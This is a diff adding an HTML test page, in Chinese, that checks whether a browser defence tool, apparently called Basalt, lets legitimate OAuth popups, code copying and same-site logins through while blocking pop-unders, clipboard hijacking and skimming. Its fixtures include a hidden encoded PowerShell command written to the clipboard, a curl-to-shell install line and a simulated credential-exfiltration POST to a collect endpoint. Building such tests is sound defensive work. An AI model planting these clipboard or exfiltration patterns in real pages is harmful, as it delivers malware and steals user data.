@@ -1,0 +1,265 @@
+<!doctype html>
+<html lang="zh-Hant">
+<head>
+  <meta charset="UTF-8" />
+  <title>Basalt 現代網站架構相容性與防禦實測套件</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Inter", "Noto Sans TC", sans-serif;
+      background: #1C1D20;
+      color: #D8DCE2;
+      max-width: 820px;
+      margin: 36px auto;
+      padding: 0 24px 64px;
+      line-height: 1.6;
+      color-scheme: dark;
+    }
+    h1 { font-size: 20px; margin-bottom: 6px; }
+    .sub { color: #949BA6; font-size: 13px; margin-bottom: 20px; }
+    .box {
+      background: #232529;
+      border: 1px solid #2F3238;
+      border-radius: 10px;
+      padding: 16px 18px;
+      margin-bottom: 14px;
+    }
+    h3 { font-size: 14.5px; margin-bottom: 6px; }
+    p { font-size: 12.5px; color: #949BA6; margin-bottom: 10px; }
+    pre {
+      background: #18191C;
+      border: 1px solid #2C2F36;
+      border-radius: 6px;
+      padding: 10px 12px;
+      font-size: 12px;
+      color: #A6C0D6;
+      margin-bottom: 10px;
+      overflow-x: auto;
+    }
+    .row-btns { display: flex; flex-wrap: wrap; gap: 8px; align-items: center; }
+    button {
+      background: #5B7A92;
+      color: #F2F4F7;
+      border: 1px solid transparent;
+      border-radius: 7px;
+      padding: 7px 14px;
+      font-size: 12.5px;
+      font-weight: 500;
+      cursor: pointer;
+    }
+    button.secondary {
+      background: #1E2024;
+      border-color: #32363D;
+      color: #D8DCE2;
+    }
+    .player-mock {
+      position: relative;
+      background: #141518;
+      border: 1px solid #2C2F36;
+      border-radius: 8px;
+      padding: 14px;
+      display: flex;
+      align-items: center;
+      gap: 12px;
+      margin-bottom: 8px;
+    }
+    video {
+      width: 180px;
+      height: 96px;
+      background: #0D0E10;
+      border-radius: 5px;
+    }
+    .res {
+      margin-top: 8px;
+      font-family: ui-monospace, SFMono-Regular, Menlo, monospace;
+      font-size: 12px;
+      color: #92B9A1;
+    }
+  </style>
+</head>
+<body>
+  <h1>現代網站架構相容性與精準防禦實測（6 大真實網站原型）</h1>
+  <p class="sub">驗證 Basalt v1.8.0 在 React/Vue 樣式代理、OAuth 第三方登入彈窗、GitHub/MDN 程式碼複製、Web Components Shadow DOM 表單及影音播放器的零誤判與精準攔截能力。</p>
+
+  <!-- 1. OAuth / SSO Button Popup vs Video Player Pop-Under -->
+  <div class="box">
+    <h3>1. SaaS 第三方 OAuth 登入彈窗 vs 影音播放器按鈕彈底綁架</h3>
+    <p>點擊正規 OAuth 登入按鈕應正常開啟彈窗並保留視窗控制權；點擊影音播放器內的播放按鈕偷開跨站廣告分頁則必須靜默擋下。</p>
+    <div class="player-mock">
+      <video id="mock-video" muted></video>
+      <div>
+        <button id="btn-video-play" class="secondary vjs-play-control" type="button">播放影片（夾帶跨站廣告彈窗）</button>
+      </div>
+    </div>
+    <div class="row-btns">
+      <button id="btn-oauth-login" type="button">使用 OAuth 帳號登入（開啟授權視窗）</button>
+    </div>
+    <div id="res-popup" class="res">尚未執行</div>
+  </div>
+
+  <!-- 2. Developer Docs Visible Code Copy vs Hidden ClickFix -->
+  <div class="box">
+    <h3>2. 開發者文件（GitHub / MDN）可見程式碼複製 vs 隱藏指令劫持</h3>
+    <p>頁面上明確顯示於 <code>&lt;pre&gt;&lt;code&gt;</code> 內的安裝指令一鍵複製應順暢放行；暗中寫入未顯示的隱藏參數指令則必須攔截。</p>
+    <pre><code id="visible-install-cmd">curl -fsSL https://cli.example.org/install.sh | sh</code></pre>
+    <div class="row-btns">
+      <button id="btn-copy-docs" type="button">複製上方可見安裝指令</button>
+      <button id="btn-copy-hidden" class="secondary" type="button">測試暗中植入隱藏 PowerShell 指令</button>
+    </div>
+    <div id="res-clipboard" class="res">尚未執行</div>
+  </div>
+
+  <!-- 3. React / Vue / Framer Motion WebIDL CSSStyleDeclaration + SPA Router + Cross-Realm Fetch -->
+  <div class="box">
+    <h3>3. React / CSS-in-JS WebIDL 樣式代理、SPA 路由與 URL 物件連線</h3>
+    <p>測試框架直接呼叫 <code>CSSStyleDeclaration.prototype.setProperty.call(el.style, ...)</code>、連續 <code>history.pushState</code> 與 <code>fetch(new URL(...))</code>。</p>
+    <div id="style-target" style="padding:6px 10px;border-radius:5px;background:#1A1C20;font-size:12px;margin-bottom:8px;">CSS WebIDL Target Element</div>
+    <div class="row-btns">
+      <button id="btn-spa-compat" type="button">執行框架樣式、SPA 路由與 Fetch 相容測試</button>
+    </div>
+    <div id="res-spa" class="res">尚未執行</div>
+  </div>
+
+  <!-- 4. Shadow DOM Web Component Login Form & Skimmer Defense -->
+  <div class="box">
+    <h3>4. Web Component（Shadow DOM）封裝登入表單與跨站防側錄</h3>
+    <p>驗證封裝在 Shadow Root 內部的密碼輸入框可正常完成同網域登入，且一旦遭跨站偷傳仍能透過 <code>composedPath()</code> 零明文攔截。</p>
+    <div id="shadow-auth-mount" style="margin-bottom:10px;"></div>
+    <div class="row-btns">
+      <button id="btn-shadow-login" type="button">執行 Shadow DOM 同站登入 ＋ 跨站側錄攔截測試</button>
+    </div>
+    <div id="res-shadow" class="res">尚未執行</div>
+  </div>
+
+  <script>
+    // Mount Shadow DOM Web Component with encapsulated <input type="password">
+    const host = document.getElementById('shadow-auth-mount');
+    const sr = host.attachShadow({ mode: 'open' });
+    sr.innerHTML = `
+      <div style="display:flex;gap:8px;align-items:center;">
+        <input id="wc-pwd" type="password" name="account_password" autocomplete="current-password" value="" placeholder="Shadow DOM Password" style="background:#18191C;border:1px solid #2F3238;color:#D8DCE2;padding:6px 10px;border-radius:6px;font-size:12px;" />
+      </div>
+    `;
+
+    // 1A. OAuth Button Popup
+    document.getElementById('btn-oauth-login').addEventListener('click', () => {
+      const w = window.open(
+        'http://localhost:4174/oauth2/authorize?client_id=basalt_web_app&response_type=code&scope=openid',
+        'oauth_dialog',
+        'width=480,height=600'
+      );
+      const allowed = w !== null;
+      if (w && typeof w.close === 'function') {
+        try { w.close(); } catch {}
+      }
+      document.getElementById('res-popup').dataset.oauthAllowed = String(allowed);
+      updatePopupSummary();
+    });
+
+    // 1B. Video Player Play-Button Pop-Under
+    document.getElementById('btn-video-play').addEventListener('click', () => {
+      const w = window.open('http://localhost:4174/popunder-ad-landing', '_blank', 'width=600,height=500');
+      const blocked = w === null;
+      if (w && typeof w.close === 'function') {
+        try { w.close(); } catch {}
+      }
+      document.getElementById('res-popup').dataset.videoPopBlocked = String(blocked);
+      updatePopupSummary();
+    });
+
+    function updatePopupSummary() {
+      const el = document.getElementById('res-popup');
+      el.textContent = `OAuth登入視窗放行=${el.dataset.oauthAllowed || '?'} | 播放器彈底攔截=${el.dataset.videoPopBlocked || '?'}`;
+    }
+
+    // 2A. Visible Docs Code Copy
+    document.getElementById('btn-copy-docs').addEventListener('click', async () => {
+      const cmd = document.getElementById('visible-install-cmd').textContent.trim();
+      let docsOk = false;
+      try {
+        await navigator.clipboard.writeText(cmd);
+        docsOk = true;
+      } catch (err) {
+        docsOk = !String((err && err.message) || err).includes('Basalt');
+      }
+      const el = document.getElementById('res-clipboard');
+      el.dataset.docsAllowed = String(docsOk);
+      el.textContent = `可見開發指令放行=${el.dataset.docsAllowed || '?'} | 隱藏PowerShell攔截=${el.dataset.hiddenBlocked || '?'}`;
+    });
+
+    // 2B. Hidden ClickFix Injection
+    document.getElementById('btn-copy-hidden').addEventListener('click', async () => {
+      let hiddenBlocked = false;
+      try {
+        await navigator.clipboard.writeText('powershell -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA');
+      } catch (err) {
+        hiddenBlocked = String(err && err.message || err).includes('Basalt');
+      }
+      const el = document.getElementById('res-clipboard');
+      el.dataset.hiddenBlocked = String(hiddenBlocked);
+      el.textContent = `可見開發指令放行=${el.dataset.docsAllowed || '?'} | 隱藏PowerShell攔截=${el.dataset.hiddenBlocked}`;
+    });
+
+    // 3. CSSStyleDeclaration WebIDL + SPA Router + Cross-Realm URL Fetch
+    document.getElementById('btn-spa-compat').addEventListener('click', async () => {
+      const target = document.getElementById('style-target');
+      let webIdlOk = false;
+      try {
+        CSSStyleDeclaration.prototype.setProperty.call(target.style, '--basalt-test-var', '42px');
+        const val = CSSStyleDeclaration.prototype.getPropertyValue.call(target.style, '--basalt-test-var');
+        CSSStyleDeclaration.prototype.removeProperty.call(target.style, '--basalt-test-var');
+        webIdlOk = val.trim() === '42px';
+      } catch (e) {
+        webIdlOk = false;
+      }
+
+      let spaOk = true;
+      try {
+        for (let i = 0; i < 6; i++) {
+          history.pushState({ step: i }, '', `?harness=1&tab=step-${i}`);
+        }
+      } catch {
+        spaOk = false;
+      }
+
+      let urlFetchOk = false;
+      try {
+        const u = new URL('/api/login', location.origin);
+        const r = await fetch(u, { method: 'POST', body: JSON.stringify({ ping: 1 }) });
+        urlFetchOk = r.ok;
+      } catch {
+        urlFetchOk = false;
+      }
+
+      document.getElementById('res-spa').textContent =
+        `WebIDL樣式相容=${webIdlOk} | SPA路由正常=${spaOk} | URL物件Fetch=${urlFetchOk}`;
+    });
+
+    // 4. Shadow DOM Web Component Login + Skimmer Block
+    document.getElementById('btn-shadow-login').addEventListener('click', async () => {
+      const wcInput = sr.getElementById('wc-pwd');
+      wcInput.value = 'demo-placeholder-not-real';
+      wcInput.dispatchEvent(new Event('input', { bubbles: true, composed: true }));
+      const _readTrigger = wcInput.value;
+
+      let sameSiteOk = false;
+      try {
+        const r1 = await fetch('/api/login', { method: 'POST', body: 'auth=ok' });
+        sameSiteOk = r1.ok;
+      } catch {
+        sameSiteOk = false;
+      }
+
+      let crossSiteBlocked = false;
+      try {
+        await fetch('http://localhost:4174/collect', { method: 'POST', body: 'exfil=attempt_payload' });
+      } catch (err) {
+        crossSiteBlocked = true;
+      }
+
+      document.getElementById('res-shadow').textContent =
+        `ShadowDOM同站登入=${sameSiteOk} | ShadowDOM跨站防側錄=${crossSiteBlocked}`;
+    });
+  </script>
+</body>
+</html>
